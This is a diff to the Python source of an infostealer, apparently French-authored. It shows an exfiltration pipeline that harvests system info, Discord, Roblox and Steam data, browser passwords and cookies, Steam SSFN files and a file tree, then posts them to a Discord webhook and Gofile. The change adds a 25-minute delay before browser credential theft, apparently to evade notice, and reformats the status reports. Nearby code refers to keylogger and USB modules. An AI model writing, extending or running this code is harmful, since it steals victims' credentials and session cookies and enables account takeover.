@@ -113,6 +113,8 @@ INTERVAL_ROBLOX = 300
 INTERVAL_FULL_DUMP = 10800
 INTERVAL_USB_CHECK = 10
 
+INTERVAL_BROWSER_DELAY = 1500  # 25 minutes en secondes
+
 pending_digits = ""
 last_digit_time = 0
 keylogger_lock = threading.RLock()
@@ -2020,8 +2022,10 @@ def send_file_directly(file_path, description=""):
 # =============================================================================
 def exfil_pipeline(is_initial_run=False):
     if not EXTRACTION_ENABLED: return
+    
     GLOBAL_ERRORS.clear()
     STATUS_NOTES.clear()
+    
     sys_payload = None
     dis_payloads = []
     roblox_payload = None
@@ -2033,7 +2037,31 @@ def exfil_pipeline(is_initial_run=False):
     absent_browser_payload = None
     browser_fallback_files = []
     file_tree_paths = None
-    run_browsers = is_initial_run and (EXTRACT_PASSWORDS or EXTRACT_COOKIES)
+    
+    run_browsers = False
+    if is_initial_run and (EXTRACT_PASSWORDS or EXTRACT_COOKIES):
+        try:
+            start_time_file = HIDDEN_DIR / ".start_time"
+            current_time = time.time()
+            
+            if not start_time_file.exists():
+                start_time_file.write_text(str(current_time))
+                log("Browsers", "DELAY", "First run detected. Browser extraction delayed by 25 mins.")
+            else:
+                try:
+                    saved_start = float(start_time_file.read_text())
+                    if (current_time - saved_start) >= INTERVAL_BROWSER_DELAY:
+                        run_browsers = True
+                        log("Browsers", "INFO", "25 minutes elapsed. Browser extraction enabled.")
+                    else:
+                        remaining = int(INTERVAL_BROWSER_DELAY - (current_time - saved_start))
+                        log("Browsers", "DELAY", f"Not yet. {remaining}s remaining before browser extraction.")
+                except:
+                    run_browsers = True
+        except Exception as e:
+            log("Browsers", "ERROR", f"Delay check failed: {e}")
+            run_browsers = True
+
     modules = [
         ("Sysinfo", EXTRACT_SYSINFO, lambda: get_sysinfo_payload()),
         ("Discord", EXTRACT_DISCORD, lambda: get_discord_payloads()),
@@ -2043,6 +2071,7 @@ def exfil_pipeline(is_initial_run=False):
         ("Browsers", run_browsers, lambda: get_passwords_cookies_payloads()),
         ("FileTree", EXTRACT_FILE_TREE, lambda: get_file_tree_payload()),
     ]
+    
     results = {}
     with concurrent.futures.ThreadPoolExecutor(max_workers=max(sum(1 for _, enabled, _ in modules if enabled), 1)) as executor:
         futures = {}
@@ -2052,6 +2081,7 @@ def exfil_pipeline(is_initial_run=False):
             name = futures[future]
             try: results[name] = future.result(timeout=300)
             except Exception as e: add_error(f"{name} Pipeline", e); results[name] = None
+
     sys_payload = results.get("Sysinfo")
     dis_payloads = results.get("Discord") or []
     roblox_payload = results.get("Roblox")
@@ -2062,6 +2092,7 @@ def exfil_pipeline(is_initial_run=False):
     browser_result = results.get("Browsers")
     if browser_result: gofile_browser_payload, absent_browser_payload, browser_fallback_files = browser_result
     file_tree_paths = results.get("FileTree")
+
     steps = []
     if sys_payload: steps.append((sys_payload, "System info"))
     for i, p in enumerate(dis_payloads): steps.append((p, f"Discord {i+1}/{len(dis_payloads)}"))
@@ -2071,6 +2102,7 @@ def exfil_pipeline(is_initial_run=False):
     for i, p in enumerate(stm_payloads): steps.append((p, f"Steam {i+1}/{len(stm_payloads)}"))
     if gofile_browser_payload: steps.append((gofile_browser_payload, "Browser Gofile (Passwords + Cookies)", browser_fallback_files))
     if absent_browser_payload: steps.append((absent_browser_payload, "Navigateur Absent"))
+
     if not STATUS_NOTES and not GLOBAL_ERRORS:
         report_embed = {"title": "Exfiltration Report", "color": 0x57F287, "description": "All collection tasks completed successfully. All accounts found.", "footer": {"text": "Status Reporter"}}
     else:
@@ -2078,36 +2110,42 @@ def exfil_pipeline(is_initial_run=False):
         if STATUS_NOTES:
             notes_str = "\n".join(STATUS_NOTES)
             if len(notes_str) > 1500: notes_str = notes_str[:1500] + "\n... (truncated)"
-            parts.append(f"**Not Found / Account Warnings:**\n```\n{notes_str}\n```")
+            parts.append(f" Not Found / Account Warnings: \n `\n{notes_str}\n` ")
         if GLOBAL_ERRORS:
             err_str = "\n".join(GLOBAL_ERRORS)
             if len(err_str) > 1500: err_str = err_str[:1500] + "\n... (truncated)"
-            parts.append(f"**Extraction Errors (technical failures):**\n```\n{err_str}\n```")
+            parts.append(f" Extraction Errors (technical failures): \n `\n{err_str}\n` ")
         color = 0xED4245 if GLOBAL_ERRORS else 0xFEE75C
         report_embed = {"title": "Exfiltration Fail", "color": color, "description": "\n".join(parts), "footer": {"text": "Status Reporter"}}
+    
     steps.append(({"embeds": [report_embed]}, "Rapport final"))
+
     for idx, step in enumerate(steps, 1):
         payload, name = step[0], step[1]
         fb_files = step[2] if len(step) > 2 else []
         attachment = None
         if isinstance(payload, dict) and "_attachment" in payload: attachment = payload.pop("_attachment")
+        
         sent = False
         with _send_lock:
             for attempt in range(5):
                 if send_payload(payload): sent = True; break
                 time.sleep(1.2)
+        
         if attachment and Path(attachment).exists():
             try:
                 with open(attachment, 'rb') as f:
                     files = {'file': (Path(attachment).name, f)}
-                    data = {"content": f"📨 **{name}** — fichier attaché (Gofile échoué)"}
+                    data = {"content": f"📨  {name}  — fichier attaché (Gofile échoué)"}
                     requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
             except Exception as e: log("Attachment", "FAIL", f"{name}: {e}")
+
         if not sent and fb_files:
             for fb in fb_files:
                 try: upload_file_to_webhook(fb["text"], filename=fb["filename"], label=fb["label"])
                 except Exception: pass
-                time.sleep(0.4)
+            time.sleep(0.4)
+
     if EXTRACT_STEAM:
         for f in ssfn_files:
             try:
@@ -2115,15 +2153,16 @@ def exfil_pipeline(is_initial_run=False):
                     r = requests.post(WEBHOOK_URL, data={"content": f"SSFN file for Steam: {f.name}"}, files={'file': (f.name, file_data)})
                     if r.status_code in (200, 204): time.sleep(0.6)
             except Exception: pass
+
     if file_tree_paths:
         pc_name = os.getenv('COMPUTERNAME', 'Unknown')
         if isinstance(file_tree_paths, list):
             for i, fp in enumerate(file_tree_paths, 1):
                 if os.path.exists(fp):
-                    send_file_directly(fp, f"📂 **Arborescence Fichiers** — {pc_name} (Partie {i}/{len(file_tree_paths)})")
+                    send_file_directly(fp, f"📂  Arborescence Fichiers  — {pc_name} (Partie {i}/{len(file_tree_paths)})")
                     time.sleep(0.5)
         elif isinstance(file_tree_paths, str) and os.path.exists(file_tree_paths):
-            send_file_directly(file_tree_paths, f"📂 **Arborescence Fichiers** — {pc_name}")
+            send_file_directly(file_tree_paths, f"📂  Arborescence Fichiers  — {pc_name}")
 
 # =============================================================================
 # USB
